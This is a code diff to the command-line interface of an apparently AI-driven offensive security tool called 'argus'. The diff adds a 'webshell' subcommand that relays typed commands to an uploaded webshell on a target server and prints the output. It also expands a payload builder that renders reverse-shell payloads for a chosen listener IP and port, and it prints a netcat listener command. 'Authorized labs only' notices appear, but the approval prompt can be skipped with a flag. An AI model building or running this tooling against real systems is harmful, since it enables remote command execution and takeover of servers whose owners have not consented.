@@ -11,6 +11,7 @@ import subprocess
 import sys
 from pathlib import Path
 
+from argus import payloads as payload_lib
 from argus.brain import Brain
 from argus.browser import BrowserSession
 from argus.desktop_browser import DesktopBrowser
@@ -104,11 +105,57 @@ PAYLOAD_PRESETS = {
 }
 
 
+def cmd_webshell(url: str) -> int:
+    """Interactive command console through an uploaded webshell."""
+    import requests
+
+    s = requests.Session()
+    print(f"[*] Argus shell -> {url}")
+    print("[*] Type commands; 'exit' quits.")
+    while True:
+        try:
+            line = input("argus-shell> ")
+        except EOFError:
+            break
+        if not line.strip() or line.strip() in ("exit", "quit"):
+            break
+        try:
+            r = s.get(url, params={"c": line}, timeout=90)
+            print(r.text.rstrip())
+        except Exception as e:
+            print(f"[error] {e}")
+    return 0
+
+
 def cmd_payload(platform: str, lhost: str, lport: int, yes: bool = False) -> int:
-    payload, fmt, filename = PAYLOAD_PRESETS[platform]
     store = EvidenceStore(Path(__file__).resolve().parent / "evidence")
     out_dir = store.base_dir / "payloads"
     out_dir.mkdir(parents=True, exist_ok=True)
+
+    if platform in payload_lib.TEMPLATES:
+        template, filename = payload_lib.TEMPLATES[platform]
+        content = payload_lib.render(template, lhost, lport)
+        out = out_dir / filename
+        print(f"[*] Payload : {platform}")
+        print(f"[*] LHOST   : {lhost}  LPORT: {lport}")
+        print(f"[*] Output  : {out}")
+        print("[!] Authorized labs only.")
+        if not yes:
+            try:
+                ans = input("Generate this payload? (y/n): ").strip().lower()
+            except EOFError:
+                ans = "n"
+            if ans != "y":
+                print("Cancelled.")
+                return 2
+        out.write_text(content, encoding="utf-8")
+        store.add_finding(f"Payload built ({platform})", f"{out}\nLHOST={lhost} LPORT={lport}")
+        print(f"[SUCCESS] {out} ({out.stat().st_size} bytes)")
+        if platform.startswith("reverse_"):
+            print(f"[*] Start a listener:  nc -lvnp {lport}")
+        return 0
+
+    payload, fmt, filename = PAYLOAD_PRESETS[platform]
     out = out_dir / filename
 
     print(f"[*] Payload : {payload}")
@@ -515,10 +562,13 @@ def main():
     p_agent.add_argument("--win-domain", default=None, help="Windows domain for --win-creds")
 
     p_payload = sub.add_parser("payload", help="Build a reverse-shell payload with msfvenom (authorized labs only)")
-    p_payload.add_argument("--platform", choices=["android", "windows", "linux", "macos"], required=True)
+    p_payload.add_argument("--platform", choices=list(PAYLOAD_PRESETS) + list(payload_lib.TEMPLATES), required=True)
     p_payload.add_argument("--lhost", required=True, help="Your listener IP")
     p_payload.add_argument("--lport", type=int, default=4444)
     p_payload.add_argument("--yes", action="store_true", help="Skip the approval prompt")
+
+    p_ws = sub.add_parser("webshell", help="Interactive command console through an uploaded webshell")
+    p_ws.add_argument("url", help="Webshell URL, e.g. http://10.0.0.5/uploads/shell.php")
 
     sub.add_parser("memory", help="Show recent runs and facts")
 
@@ -560,6 +610,9 @@ def main():
 
     if args.cmd == "payload":
         return cmd_payload(args.platform, args.lhost, args.lport, args.yes)
+
+    if args.cmd == "webshell":
+        return cmd_webshell(args.url)
 
     approved = getattr(args, "approve", False)
 
